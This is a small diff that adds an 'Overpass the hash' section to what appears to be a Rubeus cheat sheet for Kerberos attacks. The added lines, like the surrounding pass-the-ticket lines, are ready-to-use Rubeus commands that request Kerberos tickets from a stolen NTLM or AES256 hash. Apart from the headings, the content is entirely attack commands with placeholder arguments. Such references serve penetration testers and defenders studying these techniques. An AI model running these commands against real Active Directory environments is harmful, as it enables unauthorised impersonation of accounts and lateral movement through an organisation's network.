@@ -39,4 +39,16 @@ Rubeus.exe ptt /luid:<luid> /ticket:<base64 encoded ticket>
 Rubeus.exe ptt /ticket:<.kirbi file>
 ```
 
+## Overpass the hash
+
+```
+Rubeus.exe asktgt /user:<username> /ntlm:<ntlm hash> /nowrap
+```
+
+If you want a TGT encrypted with AES256:
+
+```
+Rubeus.exe asktgt /user:<username> /aes256:<aes256 hash> /nowrap
+```
+
 
